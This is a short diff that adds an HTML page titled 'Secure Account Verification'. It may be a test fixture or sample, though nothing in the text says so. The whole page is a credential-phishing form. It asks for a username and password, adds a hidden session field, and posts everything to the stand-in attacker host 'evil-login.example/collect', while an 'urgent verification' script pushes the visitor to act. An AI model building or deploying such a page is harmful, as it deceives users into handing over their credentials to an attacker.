@@ -1,0 +1,13 @@
+<!doctype html>
+<html>
+<head><title>Secure Account Verification</title></head>
+<body>
+  <form action="https://evil-login.example/collect" method="post">
+    <input type="hidden" name="session" value="token">
+    <input type="text" name="username">
+    <input type="password" name="password">
+    <button>Verify account now</button>
+  </form>
+  <script>document.write("urgent verification")</script>
+</body>
+</html>
